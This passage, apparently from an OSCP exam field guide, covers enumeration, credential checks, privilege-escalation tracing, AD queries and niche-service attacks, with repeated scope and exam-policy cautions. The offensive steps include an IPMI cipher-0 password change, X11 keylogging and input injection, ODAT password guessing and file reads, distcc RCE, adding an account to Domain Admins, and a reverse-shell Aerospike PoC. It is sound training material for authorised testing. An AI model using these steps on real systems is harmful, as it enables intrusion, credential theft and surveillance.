+<p class="note">A top-50 UDP pass is a sample. Investigate plausible UDP services from roles/evidence and use a selected <code>-sU -sV -p</code> follow-up or native request to resolve ambiguity. Select NSE scripts after identifying the protocol and reviewing their function. Preserve failures as incomplete coverage, avoid fixed aggressive rates without loss checks, and review full TCP results for ports missed by the quick view.</p>
+<div class="panel"><h3 id="nav-fast-sweep-wrappers">Optional one-shot sweep wrappers</h3><p class="note">AutoRecon and RustScan can coordinate enumeration, but neither is exam-approved in every configuration. AutoRecon may already invoke enum4linux/enum4linux-ng on SMB and feroxbuster on HTTP (via dirbuster); inspect installed plugins and output before standalone reruns. Verify the actual child tools and selected options for prohibited or high-impact behavior; findings remain leads, not conclusions. Read every file they write and confirm each finding by hand; keep the manual baseline above so you can still reason about what changed.</p><pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># AutoRecon (Tib3rius): full port sweep, then per-service enumeration into ./results
+sudo apt install autorecon || pipx install git+https://github.com/Tib3rius/AutoRecon.git
+command -v autorecon                    # check the operator's installed executable
+sudo env "PATH=$PATH" autorecon "$IP"     # privileged SYN + UDP scans; preserves pipx PATH
+# Confirm UDP scan output exists; inspect the recorded child commands and failures.
+# Verify selected plugins before launch. A failed UDP scan is not an empty UDP surface.
+# RustScan: fast port discovery piped straight into nmap for versions + default scripts
+rustscan -a $IP -- -sCV -oA scans/rustscan
+# Inspect configured plugins and child-tool options before running; neither wrapper is blanket exam-approved.
+# Fast is not complete: keep the full nmap -p- above as the baseline and re-check thin results.</code></pre>
+<p class="note"><strong>On this Kali, load an evidence profile and run <code>autorecon-exam --udp "$IP"</code>.</strong> The wrapper uses the reviewed user config/plugins, scans all TCP plus the top 100 UDP ports, and follows up observed SNMP without making the whole AutoRecon run root-owned. Review its printed run directory's <code>_triage.md</code> and <code>_coverage.md</code>. Direct <code>sudo autorecon</code> reads separate root files; re-run Super-AutoRecon&#8217;s <code>./install.sh</code> and verify its output first. <a href="field-autorecon.html#speed-settings">Settings</a> · <a href="field-autorecon.html#local-additions">Details</a>.</p>
+</div>
+<div class="callout warn"><strong>Accuracy before speed.</strong> A fixed high <code>--min-rate</code> can miss ports on unstable VPN paths. Keep the slower result as the baseline and validate unexpected gaps with a focused scan.</div>
+<div class="callout"><strong>Banner → OS/distro (heuristic; confirm with <code>nmap -O</code>/<code>-sCV</code>):</strong> ping TTL lands near <code>64</code> for Linux/Unix, <code>128</code> for Windows, <code>255</code> for network gear (it decrements per hop, so read "close to"). An OpenSSH banner suggests a package family, but backports/custom builds prevent exact release or architecture conclusions — e.g. <code>7.9p1</code>/<code>8.4p1</code>/<code>9.2p1</code> = Debian 10/11/12; <code>8.2p1</code>/<code>8.9p1</code>/<code>9.6p1</code> = Ubuntu 20.04/22.04/24.04 — and Apache prints <code>(Ubuntu)</code>/<code>(Debian)</code> in its Server header. IIS version maps to Windows: <code>10.0</code> = Win10 / Server 2016+, <code>8.5</code> = Server 2012 R2, <code>7.5</code> = Server 2008 R2. Use this only to choose questions to verify. Before selecting a local exploit, confirm the installed package and patch state. Before transferring a binary, measure the target architecture with <code>uname -m</code>/<code>file</code> or Windows OS and process bitness; a remote banner does not establish it.</div>
+<h2 id="hostname">A hostname changes the surface <span class="tag core">CORE</span></h2>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>echo "$IP $HOST $FQDN" | sudo tee -a /etc/hosts
+getent hosts $HOST $FQDN
+
+# Repeat name-dependent surfaces
+curl -skI "http://$HOST"
+curl -skI "https://$FQDN"
+nxc smb $FQDN
+nxc ldap $DC_FQDN -u '' -p ''
+dig @$DNS "$FQDN" A</code></pre>
+<p class="note">Record the exact name used in every successful request. HTTP virtual hosts, TLS SNI, Kerberos SPNs, LDAP referrals and SMB aliases can behave differently even when the IP is identical.</p>
+<h2 id="credential">Credential differential <span class="tag core">CORE</span></h2>
+<p>Do not ask only “is the password valid?” Ask <b>where</b> it is valid and <b>what capability</b> appears. Test one justified pair at a time and watch for lockout policy.</p>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Credential differential CORE reference table</caption><thead><tr><th>Surface</th><th>First comparison</th><th>Capability to record</th></tr></thead><tbody>
+<tr><td>SMB / RPC</td><td>Anonymous vs authenticated shares, users, groups and local admin</td><td>Read/write share, host admin, domain context, signing</td></tr>
+<tr><td>LDAP / Kerberos</td><td>Bind success, users/groups/SPNs, ticket behavior</td><td>Directory visibility, roastable accounts, rights, time/name requirements</td></tr>
+<tr><td>WinRM / WMI / RDP / SSH</td><td>Authentication success vs actual logon/command right</td><td>Interactive shell, remote command, desktop, restricted account</td></tr>
+<tr><td>Web / database / FTP</td><td>Authenticated content and roles vs public baseline</td><td>Upload, query, admin route, hidden data, reusable identity</td></tr>
+</tbody></table></div>
+<p class="note">Use only a discovered service and an assigned target. Set <code>DOM</code> to the measured domain for the domain branch; use <code>--local-auth</code> for a recovered local-account branch. Stop on invalid-credential/lockout responses. These are service-specific alternatives, not a loop.</p>
+<p class="command-context">Kali · Bash · discovered SMB service</p>
+<pre data-copy-shell="bash" id="credential-service-smb"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -d "$DOM" -u "$U" -p "$P" --shares</code></pre>
+<p class="command-context">Kali · Bash · discovered LDAP service</p>
+<pre data-copy-shell="bash" id="credential-service-ldap"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -d "$DOM" -u "$U" -p "$P" --users --groups --dc-list</code></pre>
+<p class="command-context">Kali · Bash · discovered WINRM service</p>
+<pre data-copy-shell="bash" id="credential-service-winrm"><button class="copy" type="button">copy</button><code>nxc winrm "$IP" -d "$DOM" -u "$U" -p "$P"</code></pre>
+<p class="command-context">Kali · Bash · discovered RDP service</p>
+<pre data-copy-shell="bash" id="credential-service-rdp"><button class="copy" type="button">copy</button><code>nxc rdp "$IP" -d "$DOM" -u "$U" -p "$P"</code></pre>
+<p class="command-context">Kali · Bash · discovered SSH service</p>
+<pre data-copy-shell="bash" id="credential-service-ssh"><button class="copy" type="button">copy</button><code>nxc ssh "$IP" -u "$U" -p "$P"</code></pre>
+<p class="command-context">Kali · Bash · discovered MSSQL service</p>
+<pre data-copy-shell="bash" id="credential-service-mssql"><button class="copy" type="button">copy</button><code>nxc mssql "$IP" -d "$DOM" -u "$U" -p "$P"</code></pre>
+
+<div class="callout"><strong>Interpret the result.</strong> Authentication, authorization, remote logon, and administrative execution are four different observations. Record them separately.</div>
+<h2 id="shell">Local shell: map the new vantage point <span class="tag core">CORE</span></h2>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-linux-identity-network">Linux: identity + network</h3><pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>id; groups; sudo -l
+hostname -f; uname -a
+ip -brief address; ip route
+ip neigh; cat /etc/hosts; cat /etc/resolv.conf
+ss -lntup; ss -lxnp
+env | sort
+findmnt; cat /etc/fstab; cat /etc/exports 2&gt;/dev/null
+getent passwd; getent group</code></pre></div>
+<div class="panel"><h3 id="nav-windows-identity-network">Windows: identity + network</h3><pre data-copy-shell="cmd"><button class="copy" type="button">copy</button><code>whoami /all
+hostname
+set
+ipconfig /all
+route print
+arp -a
+netstat -ano
+net use
+netsh winhttp show proxy
+reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings" /v ProxyServer</code></pre></div>
+</div>
+<div class="callout"><strong>Check groups, then verify their effective rights:</strong> enumerate the privileged groups on the host/domain and confirm whether the identity you just landed is a member; membership is a lead. Linux: <code>id; groups</code> — <code>sudo</code>/<code>wheel</code> depend on policy; <code>adm</code> commonly grants log access, not root by itself. <code>lxd</code>/<code>docker</code>/<code>disk</code> can expose powerful host capabilities only when the relevant socket, daemon or device is accessible. Windows/AD: <code>net localgroup Administrators</code>, <code>net localgroup "Remote Management Users"</code>, <code>net group "Domain Admins" /domain</code>, plus the delegated groups (Server Operators, Backup Operators, DnsAdmins, Account Operators). First prove the smallest required capability under the current identity. Conditional state-changing examples, when that membership is actually needed and its impact is understood: <code>net localgroup Administrators &lt;me&gt; /add</code> or <code>net group "Domain Admins" &lt;me&gt; /add /domain</code>. Record whether the member already existed; remove only a membership you added. Use a fresh logon/token and refresh relevant tickets before judging the effect.</div>
+<div class="action-line"><strong>NEXT</strong><span>Compare internal listeners, routes, DNS suffixes, hosts entries and proxy settings with the external map. Only scan newly reachable addresses that are explicitly in scope.</span></div>
+<h2 id="manual-privesc">Manual privilege-escalation fallback <span class="tag core">CORE</span></h2>
+<p class="lede">If PEAS will not execute, is quarantined, produces unreadable output, or cannot be transferred, continue with built-in commands. Do not spend the foothold trying to force one script to run.</p>
+<div class="core-path">
+<a href="privesc.html#linux-privilege-escalation-manual-fallback"><b>Linux manual pass</b><span>Identity, sudo/doas, processes, timers, SUID/SGID, capabilities, ACLs, mounts, containers, credentials, and kernel facts.</span></a>
+<a href="privesc.html#windows-privilege-escalation-manual-fallback"><b>Windows manual pass</b><span>Token, services, tasks, ACLs, Registry, saved credentials, deployment residue, local listeners, and patch facts.</span></a>
+<a href="#dependencies"><b>Prove the chain</b><span>Privileged consumer → controlled dependency → effective write → reliable trigger.</span></a>
+</div>
+<div class="action-line"><strong>DO THIS NOW</strong><span>Run the identity block for the target OS, then inspect privileged consumers. Use automation later as an independent second opinion—not as the prerequisite for movement.</span></div>
+<details class="deep-dive"><summary id="nav-second-pass-local-secrets-and-operational-residue">Second pass: local secrets and operational residue <span class="tag second">SECOND PASS</span></summary><div class="details-body">
+<div class="grid-2"><div><h3 id="nav-linux">Linux</h3><ul><li>Service configs, environment files, shell history and startup files</li><li>SSH keys and agent sockets; tmux/screen sockets</li><li>Web roots, database clients, backup directories and deployment manifests</li><li>Container sockets, mounts and dangerous group memberships</li></ul></div><div><h3 id="nav-windows">Windows</h3><ul><li>PowerShell history/transcripts, unattended/Sysprep files and scheduled-task actions</li><li>IIS <code>web.config</code>, application pools and connection strings</li><li>WinSCP, PuTTY, FileZilla and RDP client residue</li><li>Mapped drives, shares, tickets, sessions and user profile files</li></ul></div></div>
+<pre><button class="copy" type="button">copy</button><code># Linux focused search
+find /home /opt /var/www -xdev -type f \( -name '*.conf' -o -name '*.ini' -o -name '*.env' -o -name '*.yml' \) -readable 2&gt;/dev/null
+find /tmp /var/tmp /dev/shm -maxdepth 2 \( -type s -o -type f \) 2&gt;/dev/null
+
+# Windows focused locations
+cmdkey /list
+dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
+dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
+dir /s /b "%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2&gt;nul</code></pre>
+</div></details>
+<h2 id="dependencies">Follow the privileged consumer <span class="tag core">CORE</span></h2><h3 id="local-control-context">Local debug and management consumers</h3><p>Correlate full process arguments, owner, listening interface and port with the actual protocol. A development/debug listener or authenticated management API may read data or execute under its service actor. Confirm protocol/authentication and inspect context before control operations; a familiar port is only a lead. Follow the <a href="advanced.html#nav-local-debug-service">debug-service reference</a> or the observed <a href="services.html">service triage</a>.</p><p class="note">Waiting for a documented event/breakpoint differs from a failed connection. Tool error/timeout output and the actual callback/capability must be recorded separately. For scheduled commands, inspect complete arguments and their expansion rather than inferring execution from writable filenames.</p>
+<p class="lede">Writable-file lists are leads, not findings. Start with something privileged that actually consumes data, then follow every dependency until a writable, controllable input meets a repeatable trigger.</p>
+<div aria-label="Privilege dependency chain" class="dependency-chain"><span>privileged consumer</span><i>→</i><span>executable / interpreter</span><i>→</i><span>arguments</span><i>→</i><span>config</span><i>→</i><span>working directory</span><i>→</i><span>child command / module / DLL</span><i>→</i><span>writable input</span><i>→</i><span>trigger</span></div>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-linux-dependency-tracing">Linux dependency tracing</h3><pre><button class="copy" type="button">copy</button><code>systemctl list-timers --all
+systemctl cat $UNIT
+systemctl show $UNIT -p User -p Group -p ExecStart -p EnvironmentFiles -p WorkingDirectory
+getfacl -p "$CHECK_PATH"
+namei -l "$CHECK_PATH"
+readlink -f "$CHECK_PATH"
+file "$BIN"; objdump -p "$BIN" | grep NEEDED
+readelf -d $BIN | grep -E 'RPATH|RUNPATH|NEEDED'
+tr '\0' ' ' &lt;/proc/$PID/cmdline
+tr '\0' '\n' &lt;/proc/$PID/environ
+readlink -f /proc/$PID/cwd</code></pre></div>
+<div class="panel"><h3 id="nav-windows-dependency-tracing">Windows dependency tracing</h3><pre><button class="copy" type="button">copy</button><code>sc.exe qc $SERVICE
+sc.exe queryex $SERVICE
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\$SERVICE" /s
+schtasks /query /fo LIST /v
+icacls "$CHECK_PATH"
+
+# Optional Sysinternals verifier: inspect, do not grant rights
+accesschk.exe -accepteula -qv -c $SERVICE
+accesschk.exe -accepteula -qv "$CHECK_PATH"
+accesschk.exe -accepteula -qv -k "HKLM\SYSTEM\CurrentControlSet\Services\$SERVICE"</code></pre></div>
+</div>
+<div class="callout warn"><strong>Proof standard:</strong> identify the privileged principal, exact consumed object, effective permission, execution order, and reliable trigger. Do not replace an unclear chain with blind modification.</div>
+<details class="deep-dive"><summary id="nav-second-pass-unusual-local-privilege-dependencies">Second pass: unusual local privilege dependencies <span class="tag second">SECOND PASS</span></summary><div class="details-body">
+<ul>
+<li><b>Linux:</b> systemd drop-ins and environment files; logrotate; supervisor/monit; wildcard expansion; writable language import paths; loader search paths; Polkit/D-Bus; Unix sockets; SSH-agent sockets; NFS UID/GID assumptions; shell startup files; backup permission drift; container sockets, mounts and capabilities.</li>
+<li><b>Windows:</b> service executable parent directories, service registry keys, config/DLL search paths, named pipes/global objects, task working directories, writable IIS content/configuration, PowerShell transcripts, deployment residue, mapped drives and user-client session stores.</li>
+</ul>
+<p>For each lead, return to the dependency chain above. A writable object matters only if the privileged consumer reaches it in the observed context.</p>
+</div></details>
+<h2 id="ad-fallback">Windows and AD native fallbacks <span class="tag second">SECOND PASS</span></h2>
+<p>If NetExec or a collector fails, preserve the question and change the interface. The fallback should independently answer identity, directory, host-access, or graph questions.</p>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-built-in-windows-discovery">Built-in Windows discovery</h3><pre><button class="copy" type="button">copy</button><code>REM CMD: define DOM with set "DOM=example.local" first.
+whoami /all
+set
+nltest /dsgetdc:%DOM%
+nltest /dclist:%DOM%
+net user /domain
+net group /domain
+net group "Domain Admins" /domain
+setspn -Q */*</code></pre></div>
+<div class="panel"><h3 id="nav-smb-rpc-manual-fallback">SMB / RPC manual fallback</h3><pre><button class="copy" type="button">copy</button><code>rpcclient -U '' -N $DC
+rpcclient -U "$DOM/$U%$P" $DC
+
+# At the rpcclient prompt: replace $RID and $DOMSID literally; no shell expansion
+srvinfo
+querydominfo
+getdompwinfo
+enumdomusers
+enumdomgroups
+querydispinfo
+queryuser $RID
+querygroupmem $RID
+lookupsids $DOMSID-500</code></pre></div>
+</div>
+<details><summary id="nav-read-only-powerview-query-set">Read-only PowerView query set</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>Import-Module .\PowerView.ps1
+Get-Domain
+Get-DomainController
+Get-DomainUser
+Get-DomainGroup
+Get-DomainComputer
+Get-DomainTrust
+Get-DomainGPO
+Get-DomainUser -SPN
+Get-DomainObjectAcl -Identity $OBJECT -ResolveGUIDs
+Get-NetLocalGroupMember -ComputerName $TARGET_HOST
+Get-NetSession -ComputerName $TARGET_HOST</code></pre>
+<p><span class="tag care">CHECK</span> PowerView also contains state-changing functions. Keep this fallback to explicit read-only queries unless a separately justified, reversible action is required.</p>
+</div></details>
+<details><summary id="nav-direct-sharphound-fallback">Direct SharpHound fallback</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code># The default collection is bounded and answers most graph questions
+.\SharpHound.exe
+
+# Inspect the installed version and choose only needed methods
+.\SharpHound.exe --help
+
+# Optional targeted output location/name
+.\SharpHound.exe --OutputDirectory C:\Windows\Temp --ZipFileName bh.zip</code></pre>
+<p>Use the default collection before expanding scope. Repeated session loops are longer and noisier; run one only when current-session data is essential to a specific hypothesis.</p>
+</div></details>
+<details><summary id="nav-dotnet-directorysearcher">.NET DirectorySearcher (no RSAT, no PowerView)</summary><div class="details-body">
+<p class="note">When RSAT/ActiveDirectory and PowerView are both unavailable, the .NET directory classes are present on any domain-joined Windows host and query LDAP read-only with the current user context.</p><p class="command-context">Target · PowerShell · read-only LDAP via built-in .NET classes</p><pre><button class="copy" type="button">copy</button><code># Current domain context, no modules required
+([adsisearcher]"(objectClass=user)").FindAll() | % { $_.Properties.samaccountname }
+
+# Explicit DirectorySearcher: filter + only the attributes you need
+$ds = New-Object System.DirectoryServices.DirectorySearcher
+$ds.Filter = "(&amp;(objectCategory=user)(servicePrincipalName=*))"   # SPN users
+$ds.PropertiesToLoad.AddRange(@("samaccountname","serviceprincipalname"))
+$ds.FindAll() | % { $_.Properties.samaccountname }
+
+# Kerberoast/AS-REP candidates, group members, computers: change the Filter only
+"(userAccountControl:1.2.840.113556.1.4.803:=4194304)"   # DONT_REQ_PREAUTH (AS-REP)</code></pre><p class="note">Equivalent read-only queries to <code>Get-DomainUser</code>/<code>Get-NetUser</code> when PowerView cannot be loaded. For writes or ACL abuse, go back to the vetted tooling. See <a href="ad.html">AD enumeration</a>.</p>
+</div></details>
+<h2 id="relay">Relay precondition gate <span class="tag care">CHECK POLICY</span></h2>
+<div class="callout danger"><strong>OSCP boundary:</strong> spoofing and poisoning are prohibited. Responder may be used only with poisoning/spoofing functionality disabled. Do not let a tool automate a restricted source of authentication simply because relay itself is the hypothesis.</div>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Relay precondition gate CHECK POLICY reference table</caption><thead><tr><th>Question</th><th>Evidence required before action</th><th>Why it matters</th></tr></thead><tbody>
+<tr><td>Where does authentication originate?</td><td>A legitimate, in-scope source and a permitted trigger</td><td>Separates an observed flow from prohibited poisoning/spoofing or unjustified coercion</td></tr>
+<tr><td>What protocol and identity arrive?</td><td>NTLM/Kerberos, user/computer, local/domain, source host</td><td>Determines whether the destination can accept and authorize it</td></tr>
+<tr><td>What protections are enforced?</td><td>SMB signing; LDAP signing/channel binding; EPA; HTTPS/certificate behavior</td><td>May prevent or constrain relay even when authentication occurs</td></tr>
+<tr><td>What exact destination action exists?</td><td>Source ≠ destination where required, reachable service, concrete permission</td><td>Relay success without an authorized operation is not movement</td></tr>
+</tbody></table></div>
+<h2 id="niche">Niche sweep <span class="tag second">OPEN AFTER CORE</span></h2>
+<details class="deep-dive"><summary id="nav-uncommon-remote-services-and-first-questions">Uncommon remote services and first questions <span class="tag second">NICHE</span></summary><div class="details-body">
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Niche sweep OPEN AFTER CORE reference table</caption><thead><tr><th>Port / service</th><th>First question</th><th>Low-complexity check</th></tr></thead><tbody>
+<tr><td>23 Telnet / 79 Finger</td><td>Banner, usernames, clear-text interactive access?</td><td><code>nc -nv $IP 23</code>; <code>finger @$IP</code></td></tr>
+<tr><td>111 + dynamic RPC</td><td>Which RPC programs and mounts are exposed?</td><td><code>rpcinfo -p $IP</code>; correlate high ports</td></tr>
+<tr><td>UDP 623 IPMI</td><td>Is management exposed and which version/cipher behavior appears?</td><td>Focused Nmap IPMI discovery scripts; validate manually</td></tr>
+<tr><td>631 CUPS / IPP</td><td>Printers, jobs, administration, version?</td><td><code>curl -s http://$IP:631/</code>; <code>ipptool</code> where installed</td></tr>
+<tr><td>1099 Java RMI / 8009 AJP</td><td>What endpoint/version is bound; is access expected?</td><td>Banner and relevant Nmap discovery scripts; no blind deserialization</td></tr>
+<tr><td>1521 Oracle</td><td>SID/service name and authentication surface?</td><td><code>nmap -sV -p1521 --script oracle-sid-brute $IP</code> only if justified</td></tr>
+<tr><td>1883 MQTT / 2181 ZooKeeper</td><td>Anonymous read/write or metadata access?</td><td>Native client read-only listing before publishing or mutation</td></tr>
+<tr><td>3632 distccd / 3690 SVN / 9418 Git</td><td>Exposed build or source repository?</td><td>Service banner; read-only listing/checkout if authorized</td></tr>
+<tr><td>6000 X11</td><td>Is remote display access permitted?</td><td><code>xdpyinfo -display $IP:0</code></td></tr>
+<tr><td>2379 etcd / 8500 Consul / 4646 Nomad</td><td>Anonymous API, members, jobs, key/value secrets?</td><td>GET health/status endpoints first; avoid state changes</td></tr>
+</tbody></table></div>
+<p class="note"><strong>Five evidence-driven branches:</strong> open only the protocol actually observed. These checks list metadata or subscribe to one justified topic; a successful connection is not proof of exploitation.</p>
+<details class="deep-dive niche-service"><summary id="niche-source-repo">3632 · distcc / 3690 · SVN / 9418 · Git — source &amp; build daemons</summary><div class="details-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>svn info svn://$IP/ ; svn ls -R svn://$IP/              # anonymous svnserve: list and read
+svn checkout svn://$IP/repo ; svn log -v svn://$IP/repo  # history often holds removed secrets
+git clone git://$IP/repo.git &amp;&amp; git -C repo log -p      # git daemon: clone then mine history/objects
+searchsploit distcc                                      # distcc 3632 CVE-2004-2687: remote compile -&gt; RCE; confirm distccd first</code></pre>
+<p>Read-only listing/checkout where anonymous access is allowed; mine SVN/Git history for credentials and keys. For distcc, confirm the vulnerable <code>distccd</code> and its configuration before using the documented command-execution path.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-rmi-jmx">1099 · Java RMI / JMX registry</summary><div class="details-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nmap -sV -p 1099 --script rmi-dumpregistry "$IP"</code></pre>
+<p>Read bound object names, class/interface names, and advertised host:port endpoints. A <code>jmxconnector</code> is a lead to verify, not a shell. If the stub points to another address or dynamic port, first confirm that endpoint is in scope and reachable through the current route. Avoid blind deserialization or automated exploitation. <a href="https://nmap.org/nsedoc/scripts/rmi-dumpregistry.html">Nmap script reference</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-mqtt">1883 / 8883 · MQTT broker</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code># Subscribe to one topic discovered from an in-scope app/config; stop after 10 seconds.
+mosquitto_sub -h "$IP" -p 1883 -t 'observed/topic' -W 10 -v</code></pre>
+<p>Compare anonymous and recovered-credential access only after identifying the broker. A timeout with no messages is not a failed login. Avoid a blanket <code>#</code> subscription or publishing as a first step; retained messages may predate your connection. Port 8883 normally uses TLS and needs the correct trust/auth options. <a href="https://mosquitto.org/man/mosquitto_sub-1.html">Mosquitto client reference</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-zookeeper">2181 · ZooKeeper</summary><div class="details-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>printf srvr | nc -w 3 "$IP" 2181</code></pre>
+<p><code>srvr</code> reports server status when four-letter commands are enabled; newer configurations often whitelist only this command. If another command is rejected, do not infer the service is absent. Inspect a specific znode with an authenticated native client only when a path is learned, and do not change znodes by default. <a href="https://zookeeper.apache.org/doc/r3.6.1/zookeeperAdmin.html">ZooKeeper administration reference</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-etcd">2379 · etcd client API</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>ETCDCTL_API=3 etcdctl --write-out=table --endpoints="http://${IP}:2379" endpoint status</code></pre>
+<p>Confirm HTTP versus HTTPS and required client certificates before retrying. Status is an endpoint check; reading a known key needs separate authorization and <code>get</code>. An empty v3 result does not prove v2 data is absent, and 2380 is normally peer traffic rather than the client API. Avoid <code>--cluster</code> until every discovered endpoint is in scope. <a href="https://etcd.io/docs/v3.5/tutorials/how-to-check-cluster-status/">etcd status reference</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-consul">8500 · Consul catalog</summary><div class="details-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>curl -fsS -D - "http://${IP}:8500/v1/catalog/services"</code></pre>
+<p>The catalog GET lists registered services if your identity has <code>service:read</code>. A filtered or denied response is an ACL observation, not an empty environment. Follow only in-scope service nodes; do not register, deregister, or write KV as an enumeration step. <a href="https://developer.hashicorp.com/consul/api-docs/catalog">Consul catalog API</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-oracle">1521 · Oracle TNS</summary><div class="details-body">
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled"><code>tnscmd10g version -h $IP -p 1521          # status also leaks SERVICE_NAME / SID
+nmap -p1521 --script "oracle-tns-version,oracle-sid-brute" $IP
+odat sidguesser -s $IP -p 1521            # find the SID, then guess creds against it
+odat passwordguesser -s $IP -d &lt;SID&gt; --accounts-file accounts.txt
+sqlplus "system/manager@$IP:1521/&lt;SERVICE_NAME&gt;"  # EZCONNECT uses SERVICE_NAME; confirm a valid login
+odat utlfile -s "$IP" -d &lt;SID&gt; -U "$U" -P "$P" --getFile /etc passwd passwd.txt
+# Requires valid DB credentials, UTL_FILE rights and an allowed directory; read alone is not RCE.</code></pre>
+<p>Distinguish SID from SERVICE_NAME and confirm the connect descriptor before interpreting authentication errors. Review each selected ODAT module and enabled feature; <code>all</code> combines workflows and includes a TNS-poisoning check. Keep that broad mode outside the default exam path until every action is assessed against current restrictions. No tool name establishes approval. A scoped file read does not establish a write or execution path. <a href="https://github.com/quentinhardy/odat/blob/master-python3/odat.py">ODAT parser and module options</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-ipmi">623/udp · IPMI (BMC)</summary><div class="details-body">
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled"><code>nmap -sU -p623 --script "ipmi-version,ipmi-cipher-zero" $IP
+# A reachable IPMI 2.0 RAKP exchange may disclose a crackable authentication response for a valid account.
+# MSF ipmi_dumphashes works but SPENDS your one Metasploit target — prefer a standalone dumper.
+hashcat -m 7300 rakp.txt rockyou.txt
+hashcat -m 7300 rakp.txt -a 3 '?u?l?l?l?l?l?l?l'  # historical mask hypothesis; verify the device-specific format
+# Cipher-0 bypass (no MSF): server accepts any password
+ipmitool -I lanplus -C 0 -H $IP -U root -P x user list
+ipmitool -I lanplus -C 0 -H $IP -U root -P x user set password &lt;id&gt; NewPass1</code></pre>
+<p>Verify IPMI version, a reachable RMCP+/RAKP exchange, account validity and the supported authentication algorithm before choosing a response collector. The returned challenge/authentication data is not a raw NT hash; preserve the collector’s exact format for hashcat mode 7300. A historical iLO mask is a candidate space, not a universal factory secret. Cipher-0 is a separate enabled-cipher condition and still needs a valid account. Changing that account’s password is a target mutation, not the first validation step; an unknown original password cannot be restored safely. Metasploit auxiliary use spends the one-target allowance. <a href="https://nmap.org/nsedoc/scripts/ipmi-cipher-zero.html">Nmap cipher-zero check</a> · <a href="https://www.cisa.gov/news-events/alerts/2013/07/26/risks-using-intelligent-platform-management-interface-ipmi">Historical CISA IPMI advisory</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-x11">6000-6005 · X11</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>nmap -p6000 --script x11-access $IP         # "X server access is granted" = unauthenticated
+xdpyinfo -display $IP:0                      # confirm the display is reachable
+xwd -root -display $IP:0 -out sc.xwd &amp;&amp; convert sc.xwd sc.png   # screenshot the desktop
+xspy -display $IP:0                          # log keystrokes
+DISPLAY=$IP:0 xdotool type "id"             # inject input into the live session</code></pre>
+<p>X11 access depends on display number, authentication/access controls and extension support. Confirm the exact display with a read-only query first. The retained capture and input examples are separate capabilities; input injection changes a live session and must be a justified action on the assigned display. Access to display metadata does not prove permission to capture or inject. Read the clipboard with <code>xclip -display $IP:0 -selection clipboard -o</code>. <a href="https://book.hacktricks.wiki/en/network-services-pentesting/6000-pentesting-x11.html">HackTricks X11</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-finger">79 · Finger</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>finger @$IP                                  # who is logged in
+finger root@$IP                              # detail on one account
+finger-user-enum.pl -U /usr/share/seclists/Usernames/Names/names.txt -t $IP | less -S</code></pre>
+<p>A reachable Finger service may disclose account/session details depending on its configuration. Treat a returned name as an enumeration lead; independently verify the service and identity. Before any login guesses, apply the cumulative per-account lockout budget; a list of names is not a reason to start an SSH spray. <a href="https://book.hacktricks.wiki/en/network-services-pentesting/finger.html">HackTricks Finger</a>.</p></div></details>
+<details class="deep-dive niche-service"><summary id="niche-aerospike">3000 · Aerospike database</summary><div class="details-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nmap -sV -p3000-3004 $IP                     # data(3000) + fabric/heartbeat/info ports
+asinfo -h "$IP" -p 3000 -v build          # framed service protocol; aerospike-tools required
+asinfo -h "$IP" -p 3000 -v version        # add the observed authentication/TLS options if required
+# Raw text is NOT the service protocol on :3000. Only if a legacy text-info listener
+# is positively identified (commonly :3003 on older deployments):
+printf 'version\nbuild\n' | nc -nv -w 3 "$IP" 3003
+# The legacy telnet info listener was removed in Database 8.1; do not assume it exists.
+# Aerospike Database before 5.1.0.3 (CVE record names Community 4.9.0.5) -&gt; CVE-2020-13151: a client can register a Lua
+# user-defined function (UDF) that runs OS commands as the aerospike service account.
+# Manual: register a Lua module calling os.execute/io.popen, then invoke it on a record.
+# Public PoC (returns a reverse shell): git clone https://github.com/b4ny4n/CVE-2020-13151
+#   confirm the flags with its --help, then start a listener and run it against :3000.
+# An MSF module (aerospike_database_udf_cmd_exec) exists but spends your one exam target.</code></pre>
